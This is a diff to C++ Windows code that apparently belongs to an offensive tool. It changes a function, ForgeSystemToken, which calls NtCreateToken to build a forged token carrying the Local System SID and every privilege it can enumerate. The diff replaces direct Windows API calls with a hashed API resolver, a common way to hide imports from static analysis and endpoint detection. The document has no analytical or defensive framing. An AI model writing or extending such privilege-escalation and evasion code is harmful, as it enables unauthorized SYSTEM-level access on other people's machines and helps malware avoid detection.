@@ -5,6 +5,8 @@
 #include <vector>
 #include <iostream>
 
+#include "api_resolver.h"
+
 #define MAX_PRIV_COUNT 45
 
 namespace {
@@ -84,13 +86,24 @@ HANDLE ForgeSystemToken(
         return NULL;
     }
 
-    HMODULE hNtdll = GetModuleHandleW(L"ntdll.dll");
-    if (!hNtdll) {
-        return NULL;
-    }
-    auto NtCreateToken = (PNT_CREATE_TOKEN)GetProcAddress(hNtdll, "NtCreateToken");
+    const auto ntCreateToken =
+        rpc::api::Resolve<PNT_CREATE_TOKEN>(rpc::api::H_NtCreateToken);
+    const auto lookupPrivilegeNameW =
+        rpc::api::Resolve<decltype(&LookupPrivilegeNameW)>(
+            rpc::api::H_LookupPrivilegeNameW);
+    const auto allocateAndInitializeSid =
+        rpc::api::Resolve<decltype(&AllocateAndInitializeSid)>(
+            rpc::api::H_AllocateAndInitializeSid);
+    const auto freeSid =
+        rpc::api::Resolve<decltype(&FreeSid)>(rpc::api::H_FreeSid);
+    const auto closeHandle =
+        rpc::api::Resolve<decltype(&CloseHandle)>(rpc::api::H_CloseHandle);
 
-    if (!NtCreateToken) {
+    if (ntCreateToken == nullptr ||
+        lookupPrivilegeNameW == nullptr ||
+        allocateAndInitializeSid == nullptr ||
+        freeSid == nullptr ||
+        closeHandle == nullptr) {
         return NULL;
     }
 
@@ -147,7 +160,7 @@ HANDLE ForgeSystemToken(
         LUID luid = { i, 0 };
         wchar_t name[256];
         DWORD nameLen = 256;
-        if (LookupPrivilegeNameW(NULL, &luid, name, &nameLen)) {
+        if (lookupPrivilegeNameW(NULL, &luid, name, &nameLen)) {
             pFullPrivs->Privileges[privCount].Luid = luid;
             pFullPrivs->Privileges[privCount].Attributes = SE_PRIVILEGE_ENABLED | SE_PRIVILEGE_ENABLED_BY_DEFAULT;
             privCount++;
@@ -157,7 +170,7 @@ HANDLE ForgeSystemToken(
 
     PSID pSystemSid = NULL;
     SID_IDENTIFIER_AUTHORITY ntAuthority = SECURITY_NT_AUTHORITY;
-    AllocateAndInitializeSid(
+    allocateAndInitializeSid(
         &ntAuthority,
         1,
         SECURITY_LOCAL_SYSTEM_RID,
@@ -171,7 +184,7 @@ HANDLE ForgeSystemToken(
     TOKEN_OWNER tokenOwner = { pSystemSid };
     TOKEN_PRIMARY_GROUP tokenPrimaryGroup = { pSystemSid };
 
-    NTSTATUS status = NtCreateToken(
+    NTSTATUS status = ntCreateToken(
         &hNewToken,
         TOKEN_ALL_ACCESS,
         &oa,
@@ -188,7 +201,7 @@ HANDLE ForgeSystemToken(
     );
 
     if (pSystemSid) {
-        FreeSid(pSystemSid);
+        freeSid(pSystemSid);
     }
 
     if (status == 0 && hNewToken != NULL) {
@@ -204,7 +217,7 @@ HANDLE ForgeSystemToken(
     }
 
     if (hNewToken != NULL) {
-        CloseHandle(hNewToken);
+        closeHandle(hNewToken);
     }
     return NULL;
 }
